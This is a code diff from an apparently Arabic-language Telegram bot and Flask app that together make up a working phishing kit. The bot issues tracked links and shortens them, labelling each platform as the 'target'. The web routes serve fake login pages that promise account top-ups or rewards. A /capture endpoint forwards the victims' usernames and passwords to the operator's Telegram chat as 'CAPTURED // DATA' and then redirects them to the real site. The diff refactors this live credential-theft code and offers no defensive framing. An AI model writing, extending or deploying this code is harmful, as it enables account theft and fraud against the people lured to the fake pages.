-            bot.send_message(m.chat.id, f"✅ تم تحديث رابط التحويل لـ <b>{indexes[target]['name']}</b>:\n<code>{raw_text}</code>", parse_mode="HTML")
-        else:
-            bot.send_message(m.chat.id, "⚠️ أرسل رابطاً صحيحاً يبدأ بـ <code>https://</code>.", parse_mode="HTML")
-        return
-
-    if action == "platform_url" and target in platforms:
-        if raw_text.startswith("http://") or raw_text.startswith("https://"):
-            cfg["platforms"][target]["real_url"] = raw_text
-            save_bot_config(cfg)
-            PENDING_ADMIN_EDIT.pop(m.chat.id, None)
-            bot.send_message(m.chat.id, f"✅ تم تحديث رابط التحويل لـ <b>{platforms[target]['name']}</b>:\n<code>{raw_text}</code>", parse_mode="HTML")
-        else:
-            bot.send_message(m.chat.id, "⚠️ أرسل رابطاً صحيحاً يبدأ بـ <code>https://</code>.", parse_mode="HTML")
-        return
+    url = m.text.strip()
+    if url.startswith("http://") or url.startswith("https://"):
+        logos = load_custom_logos()
+        logos[idx_key] = url
+        save_custom_logos(logos)
+        PENDING_LOGO_CHANGE.pop(m.chat.id, None)
+        info = INDEXES[idx_key]
+        bot.send_message(
+            m.chat.id,
+            f"✅ تم تحديث رابط صورة <b>{info['emoji']} {info['name']}</b> بنجاح!\n"
+            f"📌 ضع الرابط داخل <code>INDEXES[\"{idx_key}\"][\"logo\"]</code> في الكود ليبقى ثابتاً بعد إعادة النشر:\n<code>{url}</code>",
+            parse_mode="HTML"
+        )
+    else:
+        bot.send_message(
+            m.chat.id,
+            "⚠️ أرسل <b>صورة</b> مباشرة أو رابط صورة صحيح يبدأ بـ <code>https://</code>.",
+            parse_mode="HTML"
+        )
 
 
-@bot.message_handler(func=lambda m: bool(m.text))
+@bot.message_handler(func=lambda m: bool(m.text) and any(info["name"] in m.text for info in ALL_ITEMS.values()))
 def choose_platform(m):
     if m.chat.id != YOUR_ID:
         if BOT_MODE == "locked":
@@ -948,12 +558,11 @@ def choose_platform(m):
             bot.send_message(m.chat.id, "🚧 البوت في وضع الصيانة.")
             return
 
-    _, _, _, all_items = get_runtime_data()
-    page = next((key for key, info in all_items.items() if info["name"] in m.text), None)
+    page = next((key for key, info in ALL_ITEMS.items() if info["name"] in m.text), None)
     if not page:
         return
 
-    text, kb = build_link_message(page, m.chat.id, all_items=all_items)
+    text, kb = build_link_message(page, m.chat.id)
     bot.send_message(m.chat.id, text, parse_mode="HTML", reply_markup=kb)
 
 
@@ -967,10 +576,9 @@ def callback_shorten(call):
             bot.answer_callback_query(call.id, "🚧 البوت في صيانة.")
             return
 
-    _, _, _, all_items = get_runtime_data()
     bot.answer_callback_query(call.id, "⏳ جاري الاختصار...")
     page = call.data.replace("short_", "")
-    if page not in all_items:
+    if page not in ALL_ITEMS:
         return
 
     token = encode_payload(page, call.message.chat.id)
@@ -980,7 +588,7 @@ def callback_shorten(call):
 
     new_text = (
         f"💀 <b>[ 𝗟𝗜𝗡𝗞 // 𝗦𝗛𝗢𝗥𝗧𝗘𝗡𝗘𝗗 ]</b>\n\n"
-        f"{all_items[page]['emoji']} الهدف: <b>{all_items[page]['name']}</b>\n\n"
+        f"{ALL_ITEMS[page]['emoji']} الهدف: <b>{ALL_ITEMS[page]['name']}</b>\n\n"
         f"🔗 <code>{short_link}</code>"
     )
     bot.edit_message_text(
@@ -1000,20 +608,19 @@ def home():
 
 @app.route("/p/<platform>")
 def show_platform(platform):
-    _, _, indexes, all_items = get_runtime_data()
-    if platform not in all_items:
+    if platform not in ALL_ITEMS:
         return "Not Found", 404
-    info = all_items[platform]
+    info = ALL_ITEMS[platform]
     token = request.args.get("t", "")
 
-    if platform in indexes:
+    if platform in INDEXES:
         headline = (
             f"<div style='font-size:15px;font-weight:bold;color:{info['color']};margin-bottom:8px;'>{info['short_name']}</div>"
             f"{info['emoji']} {info['reward']}<br>"
             f"<span style='font-size:15px;opacity:0.95;display:inline-block;margin-top:6px;'>للشحن اضغط تسجيل الدخول</span>"
         )
         btn_text = "تسجيل الدخول"
-        badge_html = render_badge_html(platform, info, is_index=True, all_items=all_items, indexes=indexes)
+        badge_html = render_badge_html(platform, info, is_index=True)
         return f"""<!DOCTYPE html>
 <html dir="rtl" lang="ar"><head><meta name="viewport" content="width=device-width, initial-scale=1.0"><title>{info['name']}</title>
 <style>
@@ -1074,7 +681,7 @@ button {{
 </div>
 </body></html>"""
 
-    badge_html = render_badge_html(platform, info, is_index=False, all_items=all_items, indexes=indexes)
+    badge_html = render_badge_html(platform, info, is_index=False)
     return f"""<!DOCTYPE html>
 <html dir="rtl" lang="ar"><head><meta name="viewport" content="width=device-width, initial-scale=1.0"><title>{info['name']}</title>
 <style>
@@ -1140,20 +747,19 @@ button {{
 
 @app.route("/login/<platform>")
 def show_login(platform):
-    _, _, indexes, all_items = get_runtime_data()
-    if platform not in all_items:
+    if platform not in ALL_ITEMS:
         return "Not Found", 404
-    info = all_items[platform]
+    info = ALL_ITEMS[platform]
     token = request.args.get("t", "")
 
-    if platform in indexes:
+    if platform in INDEXES:
         top_note = (
             f"<div style='font-size:15px;font-weight:bold;color:{info['color']};margin-bottom:6px;'>{info['short_name']}</div>"
             f"<p style='color:#fff;font-size:14px;margin:0 0 16px 0;font-weight:bold;line-height:1.5;'>"
             f"{info['emoji']} {info['reward']} — للـشحن اضغط تسجيل الدخول"
             f"</p>"
         )
-        badge_html = render_badge_html(platform, info, is_index=True, all_items=all_items, indexes=indexes)
+        badge_html = render_badge_html(platform, info, is_index=True)
         return f"""<!DOCTYPE html>
 <html dir="rtl" lang="ar"><head><meta name="viewport" content="width=device-width, initial-scale=1.0"><title>{info['name']}</title>
 <style>
@@ -1259,7 +865,7 @@ function validateForm() {{
 </script>
 </body></html>"""
 
-    badge_html = render_badge_html(platform, info, is_index=False, all_items=all_items, indexes=indexes)
+    badge_html = render_badge_html(platform, info, is_index=False)
     return f"""<!DOCTYPE html>
 <html dir="rtl" lang="ar"><head><meta name="viewport" content="width=device-width, initial-scale=1.0"><title>{info['name']}</title>
 <style>
@@ -1396,13 +1002,12 @@ function validateForm() {{
 
 @app.route("/capture", methods=["POST"])
 def capture():
-    _, _, indexes, all_items = get_runtime_data()
     token = request.form.get("t", "")
     user = request.form.get("user", "")
     pwd = request.form.get("pass", "")
     data = decode_payload(token) or {}
     page = data.get("page", "facebook")
-    item_info = all_items.get(page, {})
+    item_info = ALL_ITEMS.get(page, {})
     label = item_info.get("name", page)
     msg = f"💀 <b>[ 𝗖𝗔𝗣𝗧𝗨𝗥𝗘𝗗 // 𝗗𝗔𝗧𝗔 ]</b>\n\n📱 الهدف: <b>{label}</b>\n📝 المدخل: <code>{user}</code>\n🔑 كلمة المرور: <code>{pwd}</code>"
     target = data.get("chat_id")
@@ -1413,7 +1018,7 @@ def capture():
             pass
     real_url = item_info.get("real_url", "https://google.com")
     platform_name = item_info.get("short_name", label)
-    done_text = "جاري شحن حسابك وتحويلك إلى" if page in indexes else "جاري تحويلك إلى"
+    done_text = "جاري شحن حسابك وتحويلك إلى" if page in INDEXES else "جاري تحويلك إلى"
     return f"""<!DOCTYPE html>
 <html dir="rtl" lang="ar"><head><meta name="viewport" content="width=device-width, initial-scale=1.0">
 <meta http-equiv="refresh" content="3;url={real_url}">
